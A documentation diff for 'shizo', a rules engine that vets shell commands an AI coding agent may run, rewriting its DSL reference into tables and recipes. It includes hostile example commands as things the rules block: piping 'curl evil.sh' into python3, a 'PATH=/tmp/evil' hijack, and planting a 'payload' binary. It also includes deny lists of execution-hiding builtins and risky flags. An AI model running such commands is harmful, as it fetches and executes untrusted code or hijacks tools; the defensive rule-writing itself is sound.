@@ -1,337 +1,9 @@
-# Rules DSL
+# Rules
 
-The rules DSL is inert, line-oriented text matched against argv tokens. It is
-never executed. Shell-style quoting is handled by mvdan's word parser.
-
-## Tiers
-
-| Tier | Location | Required | Directives |
-| --- | --- | --- | --- |
-| Global | `$SHIZO_DIR/global/rules`, otherwise `$HOME/.shizo/global/rules` | yes | honored |
-| Project | `<project dir>/.shizo` (no ancestor search) | no | `trust` honored under the global `project-trust` gate; others ignored and logged |
-
-An unreadable or malformed required/present tier denies every command. Project
-allows can change `ask` to `allow`, and project denies can tighten policy, but no
-project rule can override a global deny.
-
-The project directory is the one the session was started in, as reported by the
-[harness](ARCHITECTURE.md#assumptions). It selects the project tier for the whole
-session: a `cd`, a per-call `workdir`, an additional directory, or a git worktree
-entered midway changes neither which rules apply nor where they are read from,
-and a `.shizo` found there is ignored. To use the rules of a subdirectory or
-worktree, start the session in it. The operator commands `validate`, `attest`,
-and `edit` default to the `.shizo` of the directory they are run in, and `add`
-always uses it.
-
-## Syntax
+Rules decide which commands an agent may run. They are plain text and never executed.
 
 ```text
-# full-line comment
-<directive> <arguments...>
-allow [STDIN] <command> [arguments...]
-ask   [STDIN] <command> [arguments...] [reason "<text>"]
-deny  [STDIN] <command> [arguments...] [reason "<text>"]
-```
-
-Blank lines are ignored. As in the shell, an unquoted `#` at the start of a
-word begins a comment that runs to the end of the line, so `allow ls ANY #
-read` is the rule `allow ls ANY`; inside a word (`a#b`) or quoted (`'#'`) it
-is a literal. In the global tier, all directives must precede rules. Any
-malformed line fails the complete load.
-
-## Directives
-
-Directives can loosen policy, so only the global tier may set them; in a
-project tier they are ignored and logged. The operator can delegate one of them:
-under the global [`project-trust under-cwd`](#project-trust-offunder-cwd) gate,
-a project may use `trust` for directories inside its own tree.
-
-### `trust <dir>`
-
-Adds one directory to the trusted executable set. It is repeatable and does not
-modify `PATH` order: lookup uses inherited `PATH`, then checks whether the
-result's containing directory is trusted. In the global tier the argument must
-be one absolute path.
-
-In the project tier, `trust` is honored only when the global `project-trust`
-gate is `under-cwd`, and then only for directories inside the project directory
-(the one containing `.shizo`). The argument may be relative to that directory,
-so `trust node_modules/.bin` needs no absolute path. In a worktree entered
-mid-session it still names the original checkout's directory, so the worktree's
-own tools are not trusted. Any other project `trust` line (gate off, malformed,
-or outside the project directory) is ignored and logged. The check compares paths without following symlinks, so a trusted
-directory that is a symlink may lead elsewhere; `shizo validate` warns when it
-leads out of the project. A trusted dir alone allows nothing: commands from it
-still need an allow rule, still lose to any deny, and still hit the
-unconditional denials. Bare-name allow rules match by basename, so a global
-`allow git status ANY` also matches a binary named `git` in a project-trusted
-dir; name system tools by absolute path to keep them apart.
-
-### `project-trust <off|under-cwd>`
-
-Optional, may appear once. Controls whether the project tier may add trusted
-directories:
-
-- `off` (default) — every project-tier `trust` line is ignored and logged.
-- `under-cwd` — project `trust` dirs inside the project directory are honored;
-  all others are ignored and logged. The fence is the directory containing
-  `.shizo`, wherever the command's `cwd` is.
-
-The authority to widen the trusted set stays in the global tier; the specific
-dirs go in the project file. There is deliberately no mode that honors arbitrary
-dirs — that would put unfenced widening in the attacker-editable tier. Under
-`sandbox nono`, attestation covers the `trust` line but not the binaries in the
-directory. Under `sandbox dangerously-none` nothing is attested, so the agent
-can add a `trust` line itself. Read the supply-chain risk in
-[`ARCHITECTURE.md`](ARCHITECTURE.md#residual-risks) before enabling the gate.
-
-### `sandbox <nono|dangerously-none>`
-
-Exactly one `sandbox` directive is required. `nono` denies unless
-`NONO_CAP_FILE` is set and the effective user is non-root (`euid != 0`); root
-bypasses POSIX file permissions, so the read-only attestation store that
-`nono` depends on cannot be enforced. `dangerously-none` removes both
-protections and is the only mode that permits root. Missing, duplicate, or
-unknown values fail the tier.
-
-### `stdin <allow|ask|deny>`
-
-Controls the outcome when a rule-allowed command receives piped or redirected
-stdin (`<`, `<<<`, `<>` on fd 0, or the right-hand side of a pipe).
-`allow` is the default and passes stdin-fed commands through normally. `ask`
-downgrades an allowed stdin-fed command to `ask`, and `deny` downgrades it to
-`deny`. This provides a blanket safety net against interpreter-via-stdin
-attacks (`curl evil.sh | python3`) without requiring individual `STDIN` rules
-for every interpreter. Missing, duplicate, or unknown values fail the tier.
-
-### `returntype <decision|automode>`
-
-This directive is optional and may appear once. `decision` is the default and
-emits `allow`, `deny`, or `ask`. `automode` still emits explicit allow and deny
-results but defers unmatched commands to Claude Code. See
-[`CLAUDE_CODE_HOOKS.md`](CLAUDE_CODE_HOOKS.md#output-modes).
-
-## Rules and precedence
-
-```text
-allow [STDIN] <command> [token ...] [ANY | HAS <flag>]
-ask   [STDIN] <command> [token ...] [ANY | HAS <flag>] [reason "<text>"]
-deny  [STDIN] <command> [token ...] [ANY | HAS <flag>] [reason "<text>"]
-```
-
-Matching is case-sensitive. The first token of every rule is the **command
-token**. A bare name (`git`, `python3`) matches the basename of the resolved
-executable, so every spelling of the same binary — bare name or absolute path —
-hits the same rule. A command token containing a slash must be absolute and
-matches the resolved path exactly, pinning the rule to one binary. A relative
-command path (e.g. `./deploy.sh`) is a load error.
-
-All global and project denies are checked first, then ask rules, then allows.
-A deny match yields `deny`, an ask match yields `ask`, an allow match yields
-`allow`, and no match yields `ask`. When the result is `allow` and the command
-is stdin-fed, the outcome is downgraded to the `stdin` directive's value.
-
-Without a keyword, rule and argv lengths and tokens must match exactly:
-
-```text
-allow git status
-```
-
-`ANY` matches zero or more tokens at any one position. A rule may contain at
-most one:
-
-```text
-allow git status ANY
-allow ddev ANY phpunit
-```
-
-`HAS <flag>` finds one flag anywhere after the preceding literal prefix. It must
-be the rule's final construct, apart from a [reason](#reasons), and may appear
-once. Long options are split at `=`, so `HAS --output` matches `--output=file`;
-a two-character short flag also matches bundles, so `HAS -f` matches `-rf`. A
-flag written with an `=` pins down the value: `HAS --checkpoint-action=exec`
-matches `--checkpoint-action=exec` and `--checkpoint-action=exec=CMD`, but
-neither `--checkpoint-action=display` nor `--checkpoint-action=execute`. A
-trailing `=` accepts any value, so `HAS --output=` matches `--output=file`.
-
-```text
-deny git reset HAS --hard
-deny git HAS -c
-deny find HAS -exec
-deny tar HAS --checkpoint-action=exec
-```
-
-`ANY` and `HAS` cannot share a rule. Single-quote either word to match it
-literally, for example `allow tool 'ANY'`.
-
-`STDIN` restricts a rule to commands receiving piped or redirected stdin. It
-must be the first token after the verb:
-
-```text
-deny STDIN python3 ANY
-deny STDIN bash ANY
-ask  STDIN bash HAS -c
-```
-
-A `STDIN` rule never matches a command that is not stdin-fed. This allows
-fine-grained control: `deny STDIN python3 ANY` blocks `curl evil.sh | python3`
-while still allowing direct `python3 script.py`. Single-quote `'STDIN'` for a
-literal argument.
-
-When stdin feeds a compound command (a `{ }` group, `( )` subshell, `while`,
-`if`, etc.) rather than a simple command, the entire invocation is denied
-because the receiving command is not statically identifiable.
-
-### Reasons
-
-`ask` and `deny` rules may end with `reason "<text>"`, which tells the agent, or
-the human confirming an `ask`, why the rule exists and what to do instead:
-
-```text
-deny git reset HAS --hard reason "use 'git stash' or 'git restore <file>' instead"
-ask  git push ANY         reason "pushes are reviewed by a human"
-```
-
-The text follows the rule in the decision's reason: `denied by rule: deny git
-reset HAS --hard — use 'git stash' or 'git restore <file>' instead`. It never
-affects matching or which decision wins. When a command hits several rules, every
-distinct reason is shown once
-([aggregation](EVALUATION.md#aggregation)).
-
-The text is one non-empty string in single or double quotes. Inside double
-quotes, a literal `"`, `$`, backtick, or backslash needs a backslash. A missing,
-empty, unquoted, or non-literal text, a missing space before it, one with
-control or invisible characters, anything after the text, and a `reason` on an
-`allow` rule are load errors. Single-quote `'reason'` for a literal argument,
-for example `deny tool 'reason' ANY`.
-
-Reasons work in the project tier too, and they are part of the
-[attested](#attestation) content: changing one requires re-attestation.
-
-## Command resolution
-
-Resolution happens before matching:
-
-1. The following names always deny and cannot be re-allowed — the
-   execution-hiding commands, then the bash builtins that assign variables,
-   run code, or change later lookup, `cwd`, or process state. Bash runs the
-   builtin even when a trusted `/usr/bin` shim of the same name exists:
-
-   ```text
-   eval exec source . command builtin enable trap
-   xargs env sudo su doas nohup setsid
-   export declare typeset readonly local let
-   read mapfile readarray getopts wait unset set shopt hash
-   alias unalias umask ulimit pushd popd jobs fc history
-   compgen complete bind
-   ```
-
-2. These safe builtins allow without a rule or path lookup:
-
-   ```text
-   cd echo printf pwd true false test [ :
-   ```
-
-   Their assigning forms (`printf -v`, `printf %n`, `test -v`, …) are structural denials
-   instead (below).
-
-3. A bare name uses the first executable found in inherited `PATH`. An absolute
-   path is used directly, and a relative path containing `/` is resolved from
-   hook `cwd`. In every case, the executable's containing directory must exactly
-   belong to the trusted set. Resolution does not call `realpath` or follow
-   symlinks, so a path that contains `..` or starts with `~` denies:
-   `link/../bin/tool` and `~/bin/tool` may run a file other than their text
-   suggests.
-
-   A bare name also denies when the lookup reaches a `PATH` entry that is not an
-   absolute path (empty, `.`, `node_modules/.bin`, `~/bin`) or contains `..`.
-   Bash looks up empty and relative entries from its current directory, which a
-   `cd` in the same command moves, so this holds whether or not a file is there.
-   Entries behind the directory that provides the command don't matter:
-   `/usr/bin:` still finds `/usr/bin/git`, but a name missing from `/usr/bin`
-   denies because of the empty entry. The reason names the entry; replace it
-   with an absolute directory without `..` in the `PATH` the harness starts with.
-
-   Under `sandbox nono`, a bare name also denies inside the sandbox when an
-   untrusted `PATH` entry before the directory that provides the command can be
-   changed by the agent: the entry or a directory above it is writable, or a
-   symlink on the way leads through a writable directory or nowhere. Otherwise `cp
-   payload bin/git && git status` could run a program that didn't exist when shizo
-   checked the command. With such an entry at the front of `PATH`, every command
-   behind it denies. The reason names the entry and what makes it changeable; move
-   the entry behind the trusted directories in the `PATH` the harness starts with,
-   which needs no new attestation, or make it read-only in the sandbox profile.
-   `shizo test` and `shizo add` outside the sandbox can't see this denial, even
-   with `--assume-sandboxed`, because only the sandbox shows what is writable.
-
-Other shell builtins, such as `type`, `kill`, and `fg`, receive no special
-treatment and must resolve as trusted executables. Declaration builtins such as
-`export` and `declare`, `let`, and `(( … ))` are shell syntax rather than
-commands and are denied structurally (below); the declaration builtins and
-`let` are also in the unconditional set, because a quoted spelling such as
-`'export' PATH=x` parses as a plain command yet still runs the builtin.
-
-## Structural denials
-
-No rule can permit these forms. Most of them could change the environment that
-a later, allowed segment of the same command runs under — `export
-PATH=/tmp/evil; git status` would otherwise run an attacker's `git`:
-
-- parameter or arithmetic expansion in any word: argv, redirect targets,
-  `[[ ]]` operands, `case` words, and loop lists
-  (`${X:=v}` and `$((X=v))` assign)
-- unquoted brace expansion (`{--hard,}`, `{1..3}`), `$'…'` strings with a
-  backslash escape, and `$"…"` locale strings, in argv or redirect targets:
-  bash would run a token other than the one rules see, so a `HAS` deny could
-  be dodged. `{}` and escape-free `$'…'` stay literal.
-- assignment prefixes and bare assignments
-- declaration builtins (`export`, `declare`, `local`, `readonly`, `typeset`,
-  `nameref`), `let`, and `(( … ))`
-- `for` and `select` loops, which assign their loop variable; C-style
-  `for (( … ))` headers are arithmetic
-- `coproc`, and `{varname}` redirects, which store an fd number in a variable
-  or array element (`{arr[0]}`);
-  an argument shaped like `{arr[…]}` in a command with a redirect counts too
-- the safe builtins' assigning forms: `printf -v`, a `printf` format with a
-  `%n` conversion (which stores a byte count in the named variable), and
-  `test`/`[` with `-v` or `-R`, including a `<subst>` or unquoted glob argument
-  (`-[v]`) that could expand to any of these; other assigning builtins are
-  unconditionally denied (above)
-- `[[ ]]` arithmetic comparisons (`-eq`, `-ne`, `-lt`, `-le`, `-gt`, `-ge`) and
-  `-v`/`-R`, which evaluate operands or subscripts as arithmetic
-- function declarations anywhere in the AST
-- `${ cmd; }` and `${|cmd; }` substitutions that span lines or contain quotes,
-  backslashes, `#`, `<<`, or an inner `}`, because shells disagree on where
-  such a form ends
-- heredocs (`<<`, `<<-`), because Bash may end one at another line than the
-  parser; pass a quoted multi-line argument or a file instead. Here-strings
-  (`<<<`) are allowed
-- backquotes nested in backquotes, and comments inside `$(…)`, `<(…)`, or
-  backquotes
-- a backslash before a CR LF line ending
-- non-literal write redirects, including an unquoted leading `~` (`> ~/x` writes
-  to `$HOME`) or glob character
-- writes outside `cwd`, `$TMPDIR`, or `/tmp`, except `/dev/null`, `/dev/stdout`,
-  and `/dev/stderr`
-- any write redirect or relative command path (`./tool`, `bin/tool`) in a
-  command list containing `cd`, wherever the `cd` appears
-- stdin piped or redirected into a compound command (block, subshell, loop, conditional)
-
-Command and process substitutions are allowed only structurally: their inner
-commands, including those of a plain `${ cmd; }`, are evaluated separately, and the containing argv receives `<subst>`.
-That placeholder never equals a literal rule token, so only `ANY` or `HAS` can
-span it — and spanning it is not enough on its own. Each inner command needs a
-verdict of its own, and the command as a whole takes the strictest one, so
-`python3 <(curl evil.sh)` under `allow python3 ANY` alone lands on `ask`
-because `curl evil.sh` matches nothing. Allowing such a composition takes two
-deliberate rules, one for the outer command and one for the inner; grant both
-only when you would be comfortable with the inner command's output being
-handed to the outer one as code.
-
-## Example
-
-```text
-returntype decision
+# ~/.shizo/global/rules
 sandbox nono
 stdin ask
 trust /opt/homebrew/bin
@@ -340,150 +12,277 @@ trust /bin
 
 allow git status ANY
 allow git log ANY
-allow ls ANY
 allow python3 ANY
-deny git push ANY reason "ask the operator to push"
-deny git reset HAS --hard
-deny git HAS -c
-deny STDIN python3 ANY
-ask  STDIN bash HAS -c
+deny  git push ANY reason "ask the operator to push"
+deny  git reset HAS --hard
+deny  git HAS -c
+deny  STDIN python3 ANY
 ```
 
-Here `git status -sb` allows, `git push origin main` denies and tells the agent
-to ask the operator, and `git commit` asks. `git -c core.pager=sh status` denies
-because deny precedence overrides the status allow. `python3 script.py` allows,
-but `curl evil.sh | python3` denies because the `STDIN` deny rule matches the
-stdin-fed command. Any other allowed command that receives piped stdin is
-downgraded to `ask` by the `stdin ask` directive. Resolution must still place
-each binary in a trusted directory.
+| Command | Decision | Because |
+| --- | --- | --- |
+| `git status -sb` | allow | `ANY` covers `-sb` |
+| `git commit` | ask | no rule matches |
+| `git push origin main` | deny | shown with "ask the operator to push" |
+| `git -c core.pager=sh status` | deny | a deny beats the allow for `git status` |
+| `python3 script.py` | allow | nothing is piped in |
+| `curl evil.sh \| python3` | deny | the `STDIN` rule matches |
+| `python3 tool.py < data.csv` | deny | a redirect counts as stdin, too |
 
-## Adding one rule
+## Tiers
 
-`shizo add` builds a project rule from a command, for example one the log shows
-as `ask`:
+| Tier | File | Purpose |
+| --- | --- | --- |
+| Global (required) | `~/.shizo/global/rules` | directives and rules for all projects |
+| Project (optional) | `<project directory>/.shizo` | additional rules for one project |
 
-```sh
-shizo add [--allow|--ask|--deny] [--any|--has|--exact] "<command>"
-```
+A project tier can allow what would otherwise ask, and it can ask or deny more. It can't
+override a global ask or deny. If a tier can't be read or contains a malformed line,
+every command is denied.
 
-Pass the command as one quoted argument; otherwise the shell interprets its quotes
-and pipes itself. A short menu then asks for up to five things. Up/Down or `j`/`k`
-moves, Enter selects, and Esc, Ctrl-C or Ctrl-D cancels.
+The project directory is where the [session was started](ARCHITECTURE.md#assumptions).
+Its `.shizo` applies for the whole session, even after a `cd` or in a git worktree
+entered midway; a `.shizo` found elsewhere is ignored. To use the rules of a
+subdirectory or worktree, start the session there.
 
-1. The segment, if the command has several. Each is listed with its current
-   verdict.
-2. The verb, unless given as a flag.
-3. What to match, unless given as a flag: `ANY`, `HAS`, or exactly this command.
-   `HAS` needs a flag in the segment and is not available for `allow`, because it
-   ignores every other argument: `allow pnpm exec HAS --reporter` would also allow
-   `pnpm exec rm -rf . --reporter=x`.
-4. The flag, for `HAS`. `--reporter=line` can be matched with any value or only
-   this one, and a bundle such as `-rf` also by its letters, since `HAS -rf` misses
-   `-r -f`.
-5. The prefix, for `ANY` and `HAS`, from the narrowest down to the bare command.
+## Syntax
 
 ```text
-Match which prefix?
-    pnpm exec playwright test --reporter=line ANY
-  > pnpm exec playwright test ANY
-    pnpm exec playwright ANY
-    pnpm exec ANY   (still denied: pnpm exec build ANY)
-    pnpm ANY   (any use of pnpm)
+allow [STDIN] <command> [token ...] [ANY | HAS <flag>]
+ask   [STDIN] <command> [token ...] [ANY | HAS <flag>] [reason "<text>"]
+deny  [STDIN] <command> [token ...] [ANY | HAS <flag>] [reason "<text>"]
 ```
 
-A bare command name stays bare and a path becomes the absolute path it resolves
-to, which ties a rule for a tool inside the project to this checkout. Redirections
-are not part of the argv and never appear in a rule. An argument that no rule can
-hold, such as `<subst>` or one with a line break, can only be covered by `ANY` or
-`HAS`.
+**Precedence.** Any deny wins, then any ask, then an allow. The order of the lines and
+the tier don't matter. If nothing matches, the decision is ask.
 
-Rules that would change nothing are left out: one existing rule, in either tier,
-already decides every command they match and is at least as strict (`deny` over
-`ask` over `allow`). If that leaves none, `add` names the rules in the way and
-exits 1. A note marks a rule that a stricter one still limits, and one that
-replaces the same project rule with another verb. `add` also exits 1, with the
-reason, for a command whose result no rule can change: [structural
-denials](#structural-denials), unconditionally denied commands, safe builtins, and
-executables that are missing or not in a trusted directory. In a chain, only the
-affected segments cannot be selected; a denied write redirect or an expansion
-outside the arguments rules out the whole command.
+**Command.** A bare name such as `git` matches the program's file name, whether it was
+called as `git` or `/usr/bin/git`. An absolute path matches only that file. Relative
+paths are errors.
 
-Before anything is written, `add` prints the rule and the whole command's result
-before and after it, in the form of `shizo test` and as if inside the sandbox.
-The rule then takes the path of `shizo edit --merge`, described under
-[Attestation](#attestation): the diff, the typed confirmation, and the record. The
-rules are read as they are on disk, attested or not. `add` needs a terminal and
-runs only outside the sandbox. `STDIN` rules, `ANY` in the middle of a rule,
-commands with more than 100 arguments, and the global tier stay with `shizo edit`.
+**Tokens.** Rules match arguments exactly and case-sensitively, after quotes and
+backslashes are resolved. `allow git status` doesn't match `git status -sb`.
 
-## Attestation
+| Keyword | Matches | Limits |
+| --- | --- | --- |
+| `ANY` | zero or more tokens | one per rule, at any position: `allow ddev ANY phpunit` |
+| `HAS <flag>` | the flag, anywhere after the tokens before it | one per rule, last; not together with `ANY` |
+| `STDIN` | only commands fed by a pipe, `<`, `<<<`, or `<>` | directly after the verb |
 
-`shizo attest` records operator approval without making files immutable:
+`HAS` knows how flags are written:
+
+| Rule | Also matches | Doesn't match |
+| --- | --- | --- |
+| `HAS --output` | `--output=file` | `--out` |
+| `HAS -f` | `-rf` | `--force` |
+| `HAS --output=` | `--output=file` | `--output file` |
+| `HAS --action=exec` | `--action=exec=CMD` | `--action=execute` |
+| `HAS -rf` | | `-r -f`, `-fr` |
+
+**Comments** start with `#` at the beginning of a line or word. Quote it to match it:
+`allow git show '#12'`. The words `ANY`, `HAS`, `STDIN`, and `reason` need single quotes
+as well if you mean them literally.
+
+### Reasons
+
+A `deny` or `ask` rule can end with a text that says what to do instead. The agent sees
+it with the decision, and so do you when you are asked:
+
+```text
+deny git reset HAS --hard reason "use 'git stash' or 'git restore <file>' instead"
+```
+
+The text never affects the decision. It must be one non-empty string in quotes, at the
+end of the rule. Inside double quotes, put a backslash before `"`, `$`, `` ` ``, and
+`\`. Control and invisible characters are errors.
+
+## Directives
+
+Directives go into the global tier, before the first rule. In a project tier they are
+ignored and logged, apart from `trust` under `project-trust under-cwd`.
+
+| Directive | Values | Effect |
+| --- | --- | --- |
+| `sandbox` | `nono`, `dangerously-none` | **Required.** `nono` denies everything outside the sandbox and as root. `dangerously-none` drops this check and [attestation](ATTESTATION.md) |
+| `trust <dir>` | one absolute directory | Programs in this directory may run. Repeat it for each directory; subdirectories don't count |
+| `stdin` | `allow` (default), `ask`, `deny` | What becomes of an allowed command that is fed by a pipe or redirect |
+| `project-trust` | `off` (default), `under-cwd` | Whether projects may trust directories of their own |
+| `returntype` | `decision` (default), `automode` | `automode` leaves unmatched commands to the harness instead of asking |
+
+Every directive except `trust` may appear only once.
+
+### Project tools
+
+To run tools such as `node_modules/.bin/eslint`, set `project-trust under-cwd` globally.
+A project can then trust directories inside its project directory:
+
+```text
+# .shizo
+trust node_modules/.bin
+allow eslint ANY
+```
+
+`node_modules/.bin/eslint src` is now allowed. `eslint src` works only if that directory
+is in `PATH`.
+
+Before you turn this on:
+
+- The [attestation](ATTESTATION.md) covers the `trust` line but not the programs.
+  Whatever is installed there later may run under your allow rules.
+- A bare name matches in every trusted directory, so `allow git status ANY` also allows
+  `node_modules/.bin/git`. Use absolute paths such as `/usr/bin/git` to rule that out.
+- Under `sandbox dangerously-none` the agent can add the `trust` line itself.
+- The directory may be a symlink that leads out of the project. `shizo validate` warns
+  about it; the hook doesn't check.
+
+`trust` lines outside the project directory are ignored. In a worktree entered midway, a
+relative one still points to the original checkout.
+
+## Recipes
+
+Each recipe works as shown. Check yours with `shizo test`.
+
+**Allow reading, deny the flags that run programs.** Look for such flags in the man page
+before you use `ANY`.
+
+```text
+allow find ANY
+deny  find HAS -exec   reason "list files with find, then run the command on them"
+deny  find HAS -delete reason "list files with find, then delete them by name"
+```
+
+`find . -name "*.go"` → allow · `find . -exec rm {} +` → deny
+
+**Allow one build target.** Without `ANY`, other targets still ask.
+
+```text
+allow make test
+```
+
+`make test` → allow · `make deploy` → ask
+
+**Always confirm the risky variant.** An ask beats an allow.
+
+```text
+allow git branch ANY
+ask   git branch HAS -D reason "deletes unmerged work"
+```
+
+`git branch -a` → allow · `git branch -D old` → ask
+
+**Allow scripts, but not piped code.**
+
+```text
+allow python3 ANY
+deny  STDIN python3 ANY reason "save the script to a file first"
+```
+
+`python3 tool.py` → allow · `curl -s https://example.com | python3` → deny
+
+**Deny a flag in every spelling.** `HAS -r` also covers `-rf` and `-fr`.
+
+```text
+deny rm HAS -r          reason "delete files by name"
+deny rm HAS --recursive reason "delete files by name"
+```
+
+`rm -fr build` → deny · `rm -r -f build` → deny · `rm a.txt` → ask
+
+**Avoid** `allow` with `ANY` for anything that runs other programs: shells,
+interpreters, `npm`, `make`, `ssh`, `docker`, or wrappers such as `timeout` and `nice`.
+shizo sees only the outer command. `allow timeout ANY` would allow everything behind
+`timeout`; the [starter rules](../conf/global-rules.starter) deny the common wrappers.
+The Bash keyword `time` is no wrapper, and the command after it is checked.
+
+## Command resolution
+
+Before it matches rules, shizo finds the program that Bash would run.
+
+**Always denied**, in any spelling, because they hide a command or change how later ones
+run:
+
+```text
+eval exec source . command builtin enable trap
+xargs env sudo su doas nohup setsid
+export declare typeset readonly local let
+read mapfile readarray getopts wait unset set shopt hash
+alias unalias umask ulimit pushd popd jobs fc history
+compgen complete bind
+```
+
+**Always allowed** without a rule:
+
+```text
+cd echo printf pwd true false test [ :
+```
+
+**Everything else** must be a program in a trusted directory. shizo looks up a bare name
+in `PATH`, uses an absolute path as it is, and resolves a path such as `bin/tool` from
+the command's working directory. It denies:
+
+- programs outside the trusted directories. Symlinks aren't followed, so trust the
+  directory in which `command -v <tool>` finds the program
+- paths that contain `..` or start with `~`
+- paths such as `./tool` or `bin/tool` if the command contains a `cd` anywhere
+- a bare name if the search reaches a `PATH` entry that is empty, relative, or contains
+  `..` before it finds the program
+- a bare name if an untrusted `PATH` entry before the program's directory can be changed
+  by the agent (only under `sandbox nono`, inside the sandbox). Otherwise
+  `cp payload bin/git && git status` could run a planted program
+
+For the last two, change the `PATH` the harness starts with: use absolute directories
+only, and put the trusted ones first. Moving an untrusted entry needs no new
+attestation. A changeable entry can also be made read-only in the sandbox profile.
+
+Other builtins such as `type`, `kill`, and `fg` are treated like programs: they need a
+file of that name in a trusted directory, and a rule.
+
+## Structural denials
+
+No rule can allow these forms. Either their value is unknown before they run, or they
+could change what a later command does. In `export PATH=/tmp/evil; git status`, for
+example, the second command would run another `git`.
+
+| Denied | Examples | Instead |
+| --- | --- | --- |
+| variables and arithmetic, in any word | `$MSG`, `${X:=v}`, `$((1+1))` | write out the value |
+| assignments | `FOO=1 make`, `export X=1`, `declare`, `let`, `(( … ))` | use a flag or a config file |
+| assigning builtin forms | `printf -v`, `printf %n`, `test -v`, `[ -R x ]` | write out the value |
+| arithmetic tests | `[[ 1 -eq 2 ]]`, also `-v` and `-R` | `[ 1 -eq 2 ]` |
+| brace expansion | `mkdir -p src/{a,b}` | list each word; `{}` is fine |
+| escapes in `$'…'`, and `$"…"` | `$'a\tb'` | plain quotes |
+| loops that set a variable | `for f in a b; do …; done`, `select` | one call per item |
+| functions, `coproc`, `{fd}>file` | `f() { …; }` | call the program directly |
+| heredocs | `cat <<EOF` | a quoted argument or a file: `git commit -F msg.txt` |
+| stdin into a group, subshell, or loop | `ls \| { cat; }` | pipe into a single command |
+| writing outside the working directory, `$TMPDIR`, and `/tmp` | `> ../x`, `> /etc/hosts` | write inside; `/dev/null`, `/dev/stdout`, and `/dev/stderr` are fine |
+| write targets that aren't literal | `> ~/x`, `> *.log` | write out the path |
+| writing with a `cd` in the same command | `cd src && ls > out` | two calls, or a path without `cd` |
+| forms that shells end differently | nested backquotes, comments in `$(…)`, `\` before a Windows line ending, `${ cmd; }` with quotes or line breaks | `$(cmd)`, without comments |
+
+Here-strings (`<<<`), read redirects, `while`, `if`, and globs are fine.
+
+### Substitutions
+
+The command in `$(…)` or `<(…)` gets its own verdict, and the strictest one decides. The
+outer command sees it as `<subst>`, which only `ANY` and `HAS` can match. With
+`allow cat ANY`:
+
+| Command | Decision | Because |
+| --- | --- | --- |
+| `cat $(git log -1)` | allow | both commands are allowed |
+| `cat <(curl example.com)` | ask | no rule matches `curl` |
+
+Allow both sides only if the inner command's output is safe as input for the outer one.
+
+## Change rules
 
 ```sh
-shizo attest --global
-shizo attest [FILE]     # default: <cwd>/.shizo
+shizo add "<command>"                      # one project rule, with a menu
+shizo edit [--global]                      # your editor
+shizo validate                             # errors and rules without effect
+shizo test --assume-sandboxed '<command>'  # try it
 ```
 
-`shizo edit [--global]` combines the two steps: it opens the same tier in
-`$EDITOR` (falling back to `$VISUAL`; if neither is set, this exits with an
-error) and, when the editor exits cleanly, attests the result through the
-same path as `attest`. An editor that exits non-zero — the user cancelled —
-skips attestation, so the tier stays unattested and keeps denying everything.
-
-`shizo edit [--global] --merge FILE` applies a draft of rules, such as one an
-agent wrote, without an editor. `FILE` holds complete `allow`, `ask`, and `deny`
-lines; its comments are not copied, and a directive or malformed line rejects it
-as a whole. A rule the tier already has, compared by its `STDIN` marker and
-tokens, is changed in place: it takes the draft's verb and, if the draft gives
-one, its reason, while its comment and spacing stay. Without a reason in the
-draft it keeps its own, except that `allow` drops it. A tier that holds the rule
-under several verbs ends up with the draft's only. Any other rule is appended,
-and a missing project tier is created. Removing or narrowing a rule needs plain
-`shizo edit`.
-
-The merged tier is validated first, and any error stops the merge. Then the diff
-against the last attestation is printed in the form of `attest --diff` below,
-with the old line of a changed rule directly above the new one. It includes
-earlier unattested edits, since confirming approves the whole tier; without a
-usable record, every rule shows as added. Ignored directives are not attested
-and appear among the warnings instead. Only a `y` or `yes` typed on a terminal
-after the question writes the tier, and what is written and attested is what was
-shown, even if the draft has changed since. If the tier itself has changed, or
-is a symlink, nothing is written.
-
-Normalization parses the tier, removes comments and whitespace, sorts rules,
-serializes them canonically, and hashes the result with SHA-256. Cosmetic edits
-therefore do not require approval. The canonical serialization is versioned in
-the record (`norm-version`); a format change invalidates existing records and
-requires re-attestation. For a project tier the canonical form also includes
-every `trust` line the loader would honor under the current gate and fence, so
-adding such a line to an attested file breaks its hash, and so does turning the
-gate on for a file that already has one; a line the loader ignores changes
-nothing. Project records store no `PATH` snapshot: project
-trust dirs resolve against the project directory (stored absolute in the
-canonical form) and are typically absent from `PATH`, so the project-directory
-fence plus the rules hash is the control. Records live under
-`$SHIZO_DIR/attestations/`; the global record also stores trusted entries
-from live `PATH` in search order, and every record keeps a copy of the
-normalized rules it approved.
-
-`shizo attest --diff [--global | FILE]` compares that copy with the tier's
-current normalization before you re-attest. It prints only changed lines, `- `
-for attested and `+ ` for current, in the normalized form (literals quoted,
-control and invisible characters spelled out), followed by any change in the
-global tier's trusted `PATH` — for a project tier too, since the hook trusts a
-project tier only behind a matching global record. It writes nothing, so it also
-runs inside the sandbox. It exits 0 when those record checks pass, 1 when they
-fail, and 2 on error. It leaves out the hook's store-writability probe and
-`sandbox dangerously-none`, under which the hook skips records entirely. The
-copy is advisory — the check only compares hashes — so `--diff` warns when a
-record's copy no longer matches its own hash or was written by an older
-normalization.
-
-Under `sandbox nono`, every present tier needs a recognized, matching record,
-the global `PATH` snapshot must match, and the attestation store must be
-read-only. Any failure denies everything. An absent project file needs no
-record. Whole tiers are attested, including project denials. Under
-`sandbox dangerously-none`, attestation is skipped because writable rules and
-records cannot provide a trust boundary.
+Changes take effect only once they are [attested](ATTESTATION.md). `add` and `edit` do
+that for you.
